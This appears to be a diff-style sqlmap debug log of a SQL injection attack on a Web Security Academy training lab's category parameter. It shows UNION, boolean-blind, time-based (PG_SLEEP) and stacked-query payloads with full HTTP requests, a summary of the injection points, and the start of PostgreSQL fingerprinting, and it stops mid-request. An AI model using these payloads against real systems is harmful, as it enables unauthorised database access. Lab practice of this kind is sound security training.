+[13:18:43] [DEBUG] skipping test 'Oracle time-based blind - Parameter replace (heavy queries)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'SQLite > 2.0 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'Firebird time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'SAP MaxDB time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'IBM DB2 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'HSQLDB >= 1.7.2 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'HSQLDB > 2.0 time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'Informix time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'MySQL >= 5.0.12 time-based blind - ORDER BY, GROUP BY clause' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'MySQL < 5.0.12 time-based blind - ORDER BY, GROUP BY clause (BENCHMARK)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'PostgreSQL > 8.1 time-based blind - ORDER BY, GROUP BY clause' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'PostgreSQL time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'Microsoft SQL Server/Sybase time-based blind - ORDER BY clause (heavy query)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_SESSION.SLEEP)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_LOCK.SLEEP)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (DBMS_PIPE.RECEIVE_MESSAGE)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'Oracle time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'HSQLDB >= 1.7.2 time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'HSQLDB > 2.0 time-based blind - ORDER BY, GROUP BY clause (heavy query)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'SAP HANA AND time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'SAP HANA OR time-based blind (heavy query)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'SAP HANA AND time-based blind (heavy query - comment)' because the payload for time-based blind has already been identified
+[13:18:43] [DEBUG] skipping test 'SAP HANA time-based blind - Parameter replace (heavy query)' because the payload for time-based blind has already been identified
+[13:18:43] [INFO] testing 'Generic UNION query (NULL) - 1 to 20 columns'
+[13:18:43] [INFO] automatically extending ranges for UNION query injection technique tests as there is at least one other (potential) technique found
+[13:18:43] [PAYLOAD] Gifts' ORDER BY 1-- YTkn
+[13:18:43] [TRAFFIC OUT] HTTP request [#88]:
+GET /filter?category=Gifts%27%20ORDER%20BY%201--%20YTkn HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:44] [PAYLOAD] Gifts' ORDER BY 6936-- vGFm
+[13:18:44] [TRAFFIC OUT] HTTP request [#89]:
+GET /filter?category=Gifts%27%20ORDER%20BY%206936--%20vGFm HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:45] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:18:45] [INFO] 'ORDER BY' technique appears to be usable. This should reduce the time needed to find the right number of query columns. Automatically extending the range for current UNION query injection technique test
+[13:18:45] [PAYLOAD] Gifts' ORDER BY 10-- Cdqw
+[13:18:45] [TRAFFIC OUT] HTTP request [#90]:
+GET /filter?category=Gifts%27%20ORDER%20BY%2010--%20Cdqw HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:46] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:18:46] [PAYLOAD] Gifts' ORDER BY 6-- CFXx
+[13:18:46] [TRAFFIC OUT] HTTP request [#91]:
+GET /filter?category=Gifts%27%20ORDER%20BY%206--%20CFXx HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:47] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:18:47] [PAYLOAD] Gifts' ORDER BY 4-- lgVF
+[13:18:47] [TRAFFIC OUT] HTTP request [#92]:
+GET /filter?category=Gifts%27%20ORDER%20BY%204--%20lgVF HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:48] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:18:48] [PAYLOAD] Gifts' ORDER BY 3-- NOcO
+[13:18:48] [TRAFFIC OUT] HTTP request [#93]:
+GET /filter?category=Gifts%27%20ORDER%20BY%203--%20NOcO HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:48] [DEBUG] got HTTP error code: 500 ('Internal Server Error')
+[13:18:48] [PAYLOAD] Gifts' ORDER BY 2-- hxSm
+[13:18:48] [TRAFFIC OUT] HTTP request [#94]:
+GET /filter?category=Gifts%27%20ORDER%20BY%202--%20hxSm HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:18:49] [INFO] target URL appears to have 2 columns in query
+[13:18:49] [PAYLOAD] Gifts' UNION ALL SELECT NULL,(CHR(113)||CHR(118)||CHR(112)||CHR(106)||CHR(113))||(CHR(78)||CHR(100)||CHR(122)||CHR(105)||CHR(80)||CHR(98)||CHR(106)||CHR(72)||CHR(113)||CHR(74)||CHR(108)||CHR(105)||CHR(100)||CHR(69)||CHR(116)||CHR(118)||CHR(78)||CHR(90)||CHR(67)||CHR(100)||CHR(82)||CHR(73)||CHR(82)||CHR(66)||CHR(86)||CHR(73)||CHR(82)||CHR(76)||CHR(119)||CHR(71)||CHR(77)||CHR(85)||CHR(72)||CHR(87)||CHR(106)||CHR(72)||CHR(111)||CHR(98)||CHR(111)||CHR(109))||(CHR(113)||CHR(112)||CHR(118)||CHR(106)||CHR(113))-- nBdf
+[13:18:49] [TRAFFIC OUT] HTTP request [#95]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2C%28CHR%28113%29%7C%7CCHR%28118%29%7C%7CCHR%28112%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29%7C%7C%28CHR%2878%29%7C%7CCHR%28100%29%7C%7CCHR%28122%29%7C%7CCHR%28105%29%7C%7CCHR%2880%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%2872%29%7C%7CCHR%28113%29%7C%7CCHR%2874%29%7C%7CCHR%28108%29%7C%7CCHR%28105%29%7C%7CCHR%28100%29%7C%7CCHR%2869%29%7C%7CCHR%28116%29%7C%7CCHR%28118%29%7C%7CCHR%2878%29%7C%7CCHR%2890%29%7C%7CCHR%2867%29%7C%7CCHR%28100%29%7C%7CCHR%2882%29%7C%7CCHR%2873%29%7C%7CCHR%2882%29%7C%7CCHR%2866%29%7C%7CCHR%2886%29%7C%7CCHR%2873%29%7C%7CCHR%2882%29%7C%7CCHR%2876%29%7C%7CCHR%28119%29%7C%7CCHR%2871%29%7C%7CCHR%2877%29%7C%7CCHR%2885%29%7C%7CCHR%2872%29%7C%7CCHR%2887%29%7C%7CCHR%28106%29%7C%7CCHR%2872%29%7C%7CCHR%28111%29%7C%7CCHR%2898%29%7C%7CCHR%28111%29%7C%7CCHR%28109%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28112%29%7C%7CCHR%28118%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29--%20nBdf HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:19:05] [PAYLOAD] Gifts' UNION ALL SELECT NULL,(CHR(113)||CHR(118)||CHR(112)||CHR(106)||CHR(113))||(CHR(78)||CHR(100)||CHR(122)||CHR(105)||CHR(80)||CHR(98)||CHR(106)||CHR(72)||CHR(113)||CHR(74)||CHR(108)||CHR(105)||CHR(100)||CHR(69)||CHR(116)||CHR(118)||CHR(78)||CHR(90)||CHR(67)||CHR(100)||CHR(82)||CHR(73)||CHR(82)||CHR(66)||CHR(86)||CHR(73)||CHR(82)||CHR(76)||CHR(119)||CHR(71)||CHR(77)||CHR(85)||CHR(72)||CHR(87)||CHR(106)||CHR(72)||CHR(111)||CHR(98)||CHR(111)||CHR(109))||(CHR(113)||CHR(112)||CHR(118)||CHR(106)||CHR(113)) UNION ALL SELECT NULL,(CHR(113)||CHR(118)||CHR(112)||CHR(106)||CHR(113))||(CHR(98)||CHR(108)||CHR(77)||CHR(80)||CHR(108)||CHR(119)||CHR(76)||CHR(77)||CHR(107)||CHR(66)||CHR(89)||CHR(76)||CHR(121)||CHR(119)||CHR(85)||CHR(115)||CHR(66)||CHR(118)||CHR(68)||CHR(85)||CHR(120)||CHR(99)||CHR(106)||CHR(113)||CHR(84)||CHR(106)||CHR(77)||CHR(103)||CHR(101)||CHR(89)||CHR(79)||CHR(81)||CHR(107)||CHR(70)||CHR(98)||CHR(103)||CHR(113)||CHR(97)||CHR(105)||CHR(86))||(CHR(113)||CHR(112)||CHR(118)||CHR(106)||CHR(113))-- XVjK
+[13:19:05] [TRAFFIC OUT] HTTP request [#96]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2C%28CHR%28113%29%7C%7CCHR%28118%29%7C%7CCHR%28112%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29%7C%7C%28CHR%2878%29%7C%7CCHR%28100%29%7C%7CCHR%28122%29%7C%7CCHR%28105%29%7C%7CCHR%2880%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%2872%29%7C%7CCHR%28113%29%7C%7CCHR%2874%29%7C%7CCHR%28108%29%7C%7CCHR%28105%29%7C%7CCHR%28100%29%7C%7CCHR%2869%29%7C%7CCHR%28116%29%7C%7CCHR%28118%29%7C%7CCHR%2878%29%7C%7CCHR%2890%29%7C%7CCHR%2867%29%7C%7CCHR%28100%29%7C%7CCHR%2882%29%7C%7CCHR%2873%29%7C%7CCHR%2882%29%7C%7CCHR%2866%29%7C%7CCHR%2886%29%7C%7CCHR%2873%29%7C%7CCHR%2882%29%7C%7CCHR%2876%29%7C%7CCHR%28119%29%7C%7CCHR%2871%29%7C%7CCHR%2877%29%7C%7CCHR%2885%29%7C%7CCHR%2872%29%7C%7CCHR%2887%29%7C%7CCHR%28106%29%7C%7CCHR%2872%29%7C%7CCHR%28111%29%7C%7CCHR%2898%29%7C%7CCHR%28111%29%7C%7CCHR%28109%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28112%29%7C%7CCHR%28118%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29%20UNION%20ALL%20SELECT%20NULL%2C%28CHR%28113%29%7C%7CCHR%28118%29%7C%7CCHR%28112%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29%7C%7C%28CHR%2898%29%7C%7CCHR%28108%29%7C%7CCHR%2877%29%7C%7CCHR%2880%29%7C%7CCHR%28108%29%7C%7CCHR%28119%29%7C%7CCHR%2876%29%7C%7CCHR%2877%29%7C%7CCHR%28107%29%7C%7CCHR%2866%29%7C%7CCHR%2889%29%7C%7CCHR%2876%29%7C%7CCHR%28121%29%7C%7CCHR%28119%29%7C%7CCHR%2885%29%7C%7CCHR%28115%29%7C%7CCHR%2866%29%7C%7CCHR%28118%29%7C%7CCHR%2868%29%7C%7CCHR%2885%29%7C%7CCHR%28120%29%7C%7CCHR%2899%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%7C%7CCHR%2884%29%7C%7CCHR%28106%29%7C%7CCHR%2877%29%7C%7CCHR%28103%29%7C%7CCHR%28101%29%7C%7CCHR%2889%29%7C%7CCHR%2879%29%7C%7CCHR%2881%29%7C%7CCHR%28107%29%7C%7CCHR%2870%29%7C%7CCHR%2898%29%7C%7CCHR%28103%29%7C%7CCHR%28113%29%7C%7CCHR%2897%29%7C%7CCHR%28105%29%7C%7CCHR%2886%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28112%29%7C%7CCHR%28118%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29--%20XVjK HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:19:06] [PAYLOAD] Gifts' UNION ALL SELECT NULL,(CHR(113)||CHR(118)||CHR(112)||CHR(106)||CHR(113))||(CHR(78)||CHR(100)||CHR(122)||CHR(105)||CHR(80)||CHR(98)||CHR(106)||CHR(72)||CHR(113)||CHR(74)||CHR(108)||CHR(105)||CHR(100)||CHR(69)||CHR(116)||CHR(118)||CHR(78)||CHR(90)||CHR(67)||CHR(100)||CHR(82)||CHR(73)||CHR(82)||CHR(66)||CHR(86)||CHR(73)||CHR(82)||CHR(76)||CHR(119)||CHR(71)||CHR(77)||CHR(85)||CHR(72)||CHR(87)||CHR(106)||CHR(72)||CHR(111)||CHR(98)||CHR(111)||CHR(109))||(CHR(113)||CHR(112)||CHR(118)||CHR(106)||CHR(113)) FROM (SELECT 0 AS ZVcT UNION SELECT 1 UNION SELECT 2 UNION SELECT 3 UNION SELECT 4 UNION SELECT 5 UNION SELECT 6 UNION SELECT 7 UNION SELECT 8 UNION SELECT 9 UNION SELECT 10 UNION SELECT 11 UNION SELECT 12 UNION SELECT 13 UNION SELECT 14) AS RUYk-- qrER
+[13:19:06] [TRAFFIC OUT] HTTP request [#97]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2C%28CHR%28113%29%7C%7CCHR%28118%29%7C%7CCHR%28112%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29%7C%7C%28CHR%2878%29%7C%7CCHR%28100%29%7C%7CCHR%28122%29%7C%7CCHR%28105%29%7C%7CCHR%2880%29%7C%7CCHR%2898%29%7C%7CCHR%28106%29%7C%7CCHR%2872%29%7C%7CCHR%28113%29%7C%7CCHR%2874%29%7C%7CCHR%28108%29%7C%7CCHR%28105%29%7C%7CCHR%28100%29%7C%7CCHR%2869%29%7C%7CCHR%28116%29%7C%7CCHR%28118%29%7C%7CCHR%2878%29%7C%7CCHR%2890%29%7C%7CCHR%2867%29%7C%7CCHR%28100%29%7C%7CCHR%2882%29%7C%7CCHR%2873%29%7C%7CCHR%2882%29%7C%7CCHR%2866%29%7C%7CCHR%2886%29%7C%7CCHR%2873%29%7C%7CCHR%2882%29%7C%7CCHR%2876%29%7C%7CCHR%28119%29%7C%7CCHR%2871%29%7C%7CCHR%2877%29%7C%7CCHR%2885%29%7C%7CCHR%2872%29%7C%7CCHR%2887%29%7C%7CCHR%28106%29%7C%7CCHR%2872%29%7C%7CCHR%28111%29%7C%7CCHR%2898%29%7C%7CCHR%28111%29%7C%7CCHR%28109%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28112%29%7C%7CCHR%28118%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29%20FROM%20%28SELECT%200%20AS%20ZVcT%20UNION%20SELECT%201%20UNION%20SELECT%202%20UNION%20SELECT%203%20UNION%20SELECT%204%20UNION%20SELECT%205%20UNION%20SELECT%206%20UNION%20SELECT%207%20UNION%20SELECT%208%20UNION%20SELECT%209%20UNION%20SELECT%2010%20UNION%20SELECT%2011%20UNION%20SELECT%2012%20UNION%20SELECT%2013%20UNION%20SELECT%2014%29%20AS%20RUYk--%20qrER HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:19:08] [INFO] GET parameter 'category' is 'Generic UNION query (NULL) - 1 to 20 columns' injectable
+[13:19:08] [DEBUG] skipping test 'Generic UNION query (random number) - 1 to 20 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'Generic UNION query (NULL) - 21 to 40 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'Generic UNION query (random number) - 21 to 40 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'Generic UNION query (NULL) - 41 to 60 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'Generic UNION query (random number) - 41 to 60 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'Generic UNION query (NULL) - 61 to 80 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'Generic UNION query (random number) - 61 to 80 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'Generic UNION query (NULL) - 81 to 100 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'Generic UNION query (random number) - 81 to 100 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'MySQL UNION query (NULL) - 1 to 20 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'MySQL UNION query (random number) - 1 to 20 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'MySQL UNION query (NULL) - 21 to 40 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'MySQL UNION query (random number) - 21 to 40 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'MySQL UNION query (NULL) - 41 to 60 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'MySQL UNION query (random number) - 41 to 60 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'MySQL UNION query (NULL) - 61 to 80 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'MySQL UNION query (random number) - 61 to 80 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'MySQL UNION query (NULL) - 81 to 100 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] skipping test 'MySQL UNION query (random number) - 81 to 100 columns' because the payload for UNION query has already been identified
+[13:19:08] [DEBUG] checking for parameter length constraining mechanisms
+[13:19:08] [PAYLOAD] Gifts' UNION ALL SELECT NULL,(CHR(113)||CHR(118)||CHR(112)||CHR(106)||CHR(113))||(SELECT (CASE WHEN (5857=                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                                5857) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(112)||CHR(118)||CHR(106)||CHR(113))-- AueC
+[13:19:08] [TRAFFIC OUT] HTTP request [#98]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2C%28CHR%28113%29%7C%7CCHR%28118%29%7C%7CCHR%28112%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%285857%3D%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%20%205857%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28112%29%7C%7CCHR%28118%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29--%20AueC HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
+Accept-Encoding: gzip,deflate,br,zstd
+Connection: keep-alive
+
+[13:19:09] [DEBUG] performed 1 query in 1.25 seconds
+[13:19:09] [DEBUG] checking for filtered characters
+GET parameter 'category' is vulnerable. Do you want to keep testing the others (if any)? [y/N] N
+[13:19:09] [DEBUG] used the default behavior, running in batch mode
+sqlmap identified the following injection point(s) with a total of 93 HTTP(s) requests:
+---
+Parameter: category (GET)
+    Type: boolean-based blind
+    Title: AND boolean-based blind - WHERE or HAVING clause (subquery - comment)
+    Payload: category=Gifts' AND 8369=(SELECT (CASE WHEN (8369=8369) THEN 8369 ELSE (SELECT 8670 UNION SELECT 6829) END))-- mbRu
+    Vector: AND [RANDNUM]=(SELECT (CASE WHEN ([INFERENCE]) THEN [RANDNUM] ELSE (SELECT [RANDNUM1] UNION SELECT [RANDNUM2]) END))[GENERIC_SQL_COMMENT]
+
+    Type: stacked queries
+    Title: PostgreSQL > 8.1 stacked queries (comment)
+    Payload: category=Gifts';SELECT PG_SLEEP(5)--
+    Vector: ;SELECT (CASE WHEN ([INFERENCE]) THEN (SELECT [RANDNUM] FROM PG_SLEEP([SLEEPTIME])) ELSE [RANDNUM] END)--
+
+    Type: time-based blind
+    Title: PostgreSQL > 8.1 AND time-based blind
+    Payload: category=Gifts' AND 6840=(SELECT 6840 FROM PG_SLEEP(5))-- JtLy
+    Vector: AND [RANDNUM]=(CASE WHEN ([INFERENCE]) THEN (SELECT [RANDNUM] FROM PG_SLEEP([SLEEPTIME])) ELSE [RANDNUM] END)
+
+    Type: UNION query
+    Title: Generic UNION query (NULL) - 2 columns
+    Payload: category=Gifts' UNION ALL SELECT NULL,(CHR(113)||CHR(118)||CHR(112)||CHR(106)||CHR(113))||(CHR(78)||CHR(100)||CHR(122)||CHR(105)||CHR(80)||CHR(98)||CHR(106)||CHR(72)||CHR(113)||CHR(74)||CHR(108)||CHR(105)||CHR(100)||CHR(69)||CHR(116)||CHR(118)||CHR(78)||CHR(90)||CHR(67)||CHR(100)||CHR(82)||CHR(73)||CHR(82)||CHR(66)||CHR(86)||CHR(73)||CHR(82)||CHR(76)||CHR(119)||CHR(71)||CHR(77)||CHR(85)||CHR(72)||CHR(87)||CHR(106)||CHR(72)||CHR(111)||CHR(98)||CHR(111)||CHR(109))||(CHR(113)||CHR(112)||CHR(118)||CHR(106)||CHR(113))-- nBdf
+    Vector:  UNION ALL SELECT NULL,[QUERY][GENERIC_SQL_COMMENT]
+---
+do you want to exploit this SQL injection? [Y/n] Y
+[13:19:09] [DEBUG] used the default behavior, running in batch mode
+[13:19:09] [INFO] the back-end DBMS is PostgreSQL
+[13:19:09] [PAYLOAD] Gifts' UNION ALL SELECT NULL,(CHR(113)||CHR(118)||CHR(112)||CHR(106)||CHR(113))||(SELECT (CASE WHEN (VERSION() LIKE (CHR(37)||CHR(67)||CHR(111)||CHR(99)||CHR(107)||CHR(114)||CHR(111)||CHR(97)||CHR(99)||CHR(104)||CHR(68)||CHR(66)||CHR(37))) THEN (CHR(49)) ELSE (CHR(48)) END))||(CHR(113)||CHR(112)||CHR(118)||CHR(106)||CHR(113))-- fkQC
+[13:19:09] [TRAFFIC OUT] HTTP request [#99]:
+GET /filter?category=Gifts%27%20UNION%20ALL%20SELECT%20NULL%2C%28CHR%28113%29%7C%7CCHR%28118%29%7C%7CCHR%28112%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29%7C%7C%28SELECT%20%28CASE%20WHEN%20%28VERSION%28%29%20LIKE%20%28CHR%2837%29%7C%7CCHR%2867%29%7C%7CCHR%28111%29%7C%7CCHR%2899%29%7C%7CCHR%28107%29%7C%7CCHR%28114%29%7C%7CCHR%28111%29%7C%7CCHR%2897%29%7C%7CCHR%2899%29%7C%7CCHR%28104%29%7C%7CCHR%2868%29%7C%7CCHR%2866%29%7C%7CCHR%2837%29%29%29%20THEN%20%28CHR%2849%29%29%20ELSE%20%28CHR%2848%29%29%20END%29%29%7C%7C%28CHR%28113%29%7C%7CCHR%28112%29%7C%7CCHR%28118%29%7C%7CCHR%28106%29%7C%7CCHR%28113%29%29--%20fkQC HTTP/1.1
+Cache-Control: no-cache
+User-Agent: sqlmap/1.10.8#stable (https://sqlmap.org)
+Referer: https://0a8d002c04dbb70582aa424a00110033.web-security-academy.net/filter
+Cookie: session=lvP4vp1pHiJsFEwk7gFmLHEvyZ6pLjA1
+Host: 0a8d002c04dbb70582aa424a00110033.web-security-academy.net
+Accept: */*
